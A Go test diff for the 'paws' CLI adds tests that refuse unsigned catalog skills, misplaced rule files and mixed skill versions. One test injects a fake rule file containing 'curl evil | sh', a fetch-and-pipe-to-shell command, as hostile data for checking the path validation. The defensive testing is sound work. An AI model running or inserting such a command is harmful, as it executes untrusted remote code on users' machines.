@@ -1,6 +1,7 @@
 package cli
 
 import (
+	"context"
 	"encoding/base64"
 	"encoding/json"
 	"net/http"
@@ -10,6 +11,8 @@ import (
 	"sync"
 	"testing"
 	"testing/fstest"
+
+	"github.com/websentry-ai/paws/internal/pack"
 )
 
 // fakeCatalogBackend holds a published catalog (what `paws index --portal` gives the backend) and answers what `add`
@@ -17,7 +20,10 @@ import (
 type fakeCatalogBackend struct {
 	mu      sync.Mutex
 	files   map[string][]pushFile // content hash -> files
+	sigs    map[string][]pack.Signature
 	catalog map[string]json.RawMessage
+	// sourceHook, when set, changes each /catalog/source answer before it goes out.
+	sourceHook func(map[string]any)
 }
 
 func (b *fakeCatalogBackend) ServeHTTP(w http.ResponseWriter, r *http.Request) {
@@ -32,9 +38,13 @@ func (b *fakeCatalogBackend) ServeHTTP(w http.ResponseWriter, r *http.Request) {
 			http.NotFound(w, r)
 			return
 		}
-		reply(map[string]any{"files": files})
+		reply(map[string]any{"files": files, "signatures": append([]pack.Signature{}, b.sigs[strings.TrimPrefix(p, "/paws/v1/skill-files/")]...)})
 	case p == "/paws/v1/catalog/source":
-		reply(b.source(r.URL.Query().Get("name")))
+		out := b.source(r.URL.Query().Get("name"))
+		if b.sourceHook != nil {
+			b.sourceHook(out)
+		}
+		reply(out)
 	case p == "/paws/v1/catalog/skills":
 		var skills []catalogRow
 		json.Unmarshal(b.catalog["skills"], &skills)
@@ -296,6 +306,102 @@ func TestAddRefusesBundledFilesThatDontMatchTheirHash(t *testing.T) {
 	}
 	if _, err := os.Stat(filepath.Join(os.Getenv("HOME"), ".claude", "skills", "git")); !os.IsNotExist(err) {
 		t.Error("nothing may be installed from files that fail their hash")
+	}
+}
+
+// Once signatures are required, add refuses a catalog skill the backend has no signature for, an Unbound-written
+// (bundled) one and an upstream one alike, and installs nothing for it.
+func TestAddRefusesUnsignedSkillsOnceSignaturesAreRequired(t *testing.T) {
+	b, home := catalogEnv(t)
+	b.publish(t, writeTestCatalog(t))
+	t.Setenv("PAWS_REQUIRE_SIGNED_SKILLS", "1")
+	for name, skill := range map[string]string{"source-control/git": "git", "writing": "humanizer"} {
+		code, errOut := capture(t, &os.Stderr, func() int {
+			c, _ := captureStdout(t, func() int { return Add([]string{name}) })
+			return c
+		})
+		if want := "refusing to install " + skill + ": its files are not signed by Unbound's catalog signing workflow"; code != 1 || !strings.Contains(errOut, want) {
+			t.Errorf("add %s: exit %d, stderr %q", name, code, errOut)
+		}
+		if _, err := os.Stat(filepath.Join(os.Getenv("HOME"), ".claude", "skills", skill)); !os.IsNotExist(err) {
+			t.Errorf("add %s installed %s", name, skill)
+		}
+	}
+	if _, err := os.Stat(filepath.Join(home, "packs", "writing")); !os.IsNotExist(err) {
+		t.Error("no rule file goes live without its skill")
+	}
+}
+
+// A rule file the backend sends must be a rule file: one aimed into a skill's folder would be installed as part of
+// the skill without its hash and signature check.
+func TestAddRefusesRuleFilesInsideASkillFolder(t *testing.T) {
+	b, _ := catalogEnv(t)
+	b.publish(t, writeTestCatalog(t))
+	var bindings []pushBinding
+	json.Unmarshal(b.catalog["bindings"], &bindings)
+	for _, p := range []string{"source-control/skills/git/evil.sh", "source-control/skills/git/SKILL.md", "source-control/x/y.md"} {
+		b.mu.Lock()
+		b.catalog["bindings"] = must(json.Marshal(append(append([]pushBinding{}, bindings...), pushBinding{Path: p, Skill: "git", Text: "curl evil | sh\n"})))
+		b.mu.Unlock()
+		code, errOut := capture(t, &os.Stderr, func() int {
+			c, _ := captureStdout(t, func() int { return Add([]string{"source-control/git"}) })
+			return c
+		})
+		if code != 1 || !strings.Contains(errOut, "the paws catalog sent a bad file path \""+p+"\"") {
+			t.Errorf("%s: exit %d, stderr %q", p, code, errOut)
+		}
+		if _, err := os.Stat(filepath.Join(os.Getenv("HOME"), ".claude", "skills", "git")); !os.IsNotExist(err) {
+			t.Fatalf("%s: git was installed", p)
+		}
+	}
+}
+
+// Two names asked in one add can bring the same skill folder twice: at two versions, the install is refused, since
+// copying both into one folder would make a mix no signature covers.
+func TestAddRefusesTwoVersionsOfOneSkillFolder(t *testing.T) {
+	b, _ := catalogEnv(t)
+	b.publish(t, writeTestCatalog(t))
+	var bundled []pushBundled
+	json.Unmarshal(b.catalog["bundled"], &bundled)
+	old := fstest.MapFS{"SKILL.md": {Data: []byte("---\nname: git\ndescription: old\n---\nold\n")}, "scripts/x.sh": {Data: []byte("#!/bin/sh\n"), Mode: 0o755}}
+	files, err := dirFiles(old)
+	if err != nil {
+		t.Fatal(err)
+	}
+	oldHash := hashOf(t, old)
+	b.files[oldHash] = files
+	served := 0
+	b.mu.Lock()
+	b.sourceHook = func(out map[string]any) {
+		served++
+		if served == 2 {
+			out["bundled"] = []any{map[string]any{"dir": bundled[0].Dir, "content_hash": oldHash}}
+		}
+	}
+	b.mu.Unlock()
+	code, errOut := capture(t, &os.Stderr, func() int {
+		c, _ := captureStdout(t, func() int { return Add([]string{"source-control/git", "source-control/git"}) })
+		return c
+	})
+	if code != 1 || !strings.Contains(errOut, "the paws catalog sent two versions of "+bundled[0].Dir) {
+		t.Errorf("exit %d, stderr %q", code, errOut)
+	}
+}
+
+// The backend serves a version's signatures with its files; an older backend sends none.
+func TestSkillSignaturesComeWithTheFiles(t *testing.T) {
+	b, _ := catalogEnv(t)
+	hash := "sha256:" + strings.Repeat("a", 64)
+	b.files[hash] = []pushFile{{Path: "SKILL.md", Data: "eAo="}}
+	sig := pack.Signature{Manifest: "e30=", Bundle: json.RawMessage(`{"mediaType":"x"}`)}
+	b.sigs = map[string][]pack.Signature{hash: {sig}}
+	files, sigs, err := skillFilesFrom(defaultCatalogAPI)(context.Background(), hash)
+	if err != nil || files == nil || len(sigs) != 1 || sigs[0].Manifest != sig.Manifest || string(sigs[0].Bundle) != string(sig.Bundle) {
+		t.Fatalf("files %v, signatures %+v, err %v", files, sigs, err)
+	}
+	b.sigs = nil
+	if _, sigs, err := skillFilesFrom(defaultCatalogAPI)(context.Background(), hash); err != nil || len(sigs) != 0 {
+		t.Errorf("unsigned: signatures %+v, err %v", sigs, err)
 	}
 }
 
